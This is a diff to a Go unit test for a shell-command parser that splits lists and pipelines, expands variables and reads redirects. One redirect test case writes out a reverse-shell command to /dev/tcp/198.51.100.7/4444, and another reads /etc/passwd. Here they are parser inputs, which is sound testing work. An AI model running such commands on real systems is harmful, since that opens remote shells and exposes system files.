@@ -21,7 +21,10 @@ func TestSplitCommandsAndArgv(t *testing.T) {
 		{"id\nwhoami\n", []string{"id", "whoami"}},
 		{" ;; ; ", nil},
 		{"cat a | grep b; id", []string{"cat a | grep b", "id"}},
-		{"sleep 1 & id", []string{"sleep 1 & id"}},
+		{"sleep 1 & id", []string{"sleep 1", "id"}},
+		{"ls 2>&1 &>/dev/null |& cat", []string{"ls 2>&1 &>/dev/null |& cat"}},
+		{"(cd /tmp; ls) && { id; whoami; }", []string{"(cd /tmp; ls)", "{ id; whoami; }"}},
+		{"echo $(id; whoami) `a;b`; id", []string{"echo $(id; whoami) `a;b`", "id"}},
 		{"echo 'unterminated; id", []string{"echo 'unterminated; id"}},
 	}
 	for _, c := range split {
@@ -47,8 +50,9 @@ func TestSplitCommandsAndArgv(t *testing.T) {
 		{"ls /nope 2>/dev/null", []string{"ls", "/nope"}},
 		{"cat < /etc/passwd", []string{"cat"}},
 		{"sleep 1 & id", []string{"sleep", "1"}},
-		{"ls $(id) `id` *", []string{"ls", "$(id)", "`id`", "*"}},
-		{"ls {a,b} $HOME", []string{"ls", "{a,b}", "$HOME"}},
+		{"ls $(id) `id` *", []string{"ls", "*"}},
+		{"ls {a,b} $HOME", []string{"ls", "{a,b}", "/home/alice"}},
+		{`echo "$(id)" "$USER" '$USER' a$NOPE`, []string{"echo", "", "alice", "$USER", "a"}},
 		{`echo a\ b "c\"d" 'e\f'`, []string{"echo", "a b", `c"d`, `e\f`}},
 		{`echo "unterminated  rest | x`, []string{"echo", "unterminated  rest | x"}},
 		{"echo 'a b", []string{"echo", "a b"}},
@@ -61,22 +65,35 @@ func TestSplitCommandsAndArgv(t *testing.T) {
 		}
 	}
 
-	// Output is suppressed for a redirect of standard output only.
-	for cmd, want := range map[string]bool{
-		"cat a > /tmp/b":         true,
-		"cat a >> /tmp/b":        true,
-		"cat a 1>/tmp/b":         true,
-		"cat a &>/dev/null":      true,
-		"cat a 2>/dev/null":      false,
-		"cat a '>' b":            false,
-		"cat a | tee b":          false,
-		"cat a":                  false,
-		`cat "a > b"`:            false,
-		"ls >/dev/null 2>&1":     true,
-		"ls 2>/dev/null >/tmp/x": true,
+	// The operators of a list, and the commands of a pipeline.
+	if got := splitCommandList("a; b && c || d & e"); !reflect.DeepEqual(got, []shellListItem{{"a", ""}, {"b", ";"}, {"c", "&&"}, {"d", "||"}, {"e", "&"}}) {
+		t.Errorf("splitCommandList: %q", got)
+	}
+	if got := splitPipeline("a | b |& c '|' d"); !reflect.DeepEqual(got, []shellStage{{"a", false}, {"b", true}, {"c '|' d", false}}) {
+		t.Errorf("splitPipeline: %+v", got)
+	}
+
+	// Redirects, read in order with their descriptors.
+	e := &shellEnv{Home: home, User: "alice", Cwd: home}
+	for cmd, want := range map[string][]shellRedir{
+		"cat a > /tmp/b":         {{fd: 1, op: ">", target: "/tmp/b"}},
+		"cat a >> /tmp/b":        {{fd: 1, op: ">>", target: "/tmp/b"}},
+		"cat a 1>/tmp/b":         {{fd: 1, op: ">", target: "/tmp/b"}},
+		"cat a &>/dev/null":      {{fd: -1, op: ">", target: "/dev/null"}},
+		"cat a 2>/dev/null":      {{fd: 2, op: ">", target: "/dev/null"}},
+		"cat a '>' b":            nil,
+		"cat a":                  nil,
+		`cat "a > b"`:            nil,
+		"ls >/dev/null 2>&1":     {{fd: 1, op: ">", target: "/dev/null"}, {fd: 2, op: "dup", target: "1", dup: 1}},
+		"ls 2>/dev/null >/tmp/x": {{fd: 2, op: ">", target: "/dev/null"}, {fd: 1, op: ">", target: "/tmp/x"}},
+		"cat < /etc/passwd":      {{fd: 0, op: "<", target: "/etc/passwd"}},
+		"bash -i >& /dev/tcp/198.51.100.7/4444 0>&1": {{fd: -1, op: ">", target: "/dev/tcp/198.51.100.7/4444"}, {fd: 0, op: "dup", target: "1", dup: 1}},
 	} {
-		if got := shellRedirectsOutput(cmd); got != want {
-			t.Errorf("shellRedirectsOutput(%q) = %v, want %v", cmd, got, want)
+		if got := e.parseSimple(cmd).redirs; !reflect.DeepEqual(got, want) {
+			t.Errorf("parseSimple(%q).redirs = %+v, want %+v", cmd, got, want)
 		}
+	}
+	if sc := e.parseSimple("A=1 B=$A x=y cmd C=2"); !reflect.DeepEqual(sc.assigns, []string{"A=1", "B=", "x=y"}) || !reflect.DeepEqual(sc.argv, []string{"cmd", "C=2"}) {
+		t.Errorf("assignments: %+v", sc)
 	}
 }
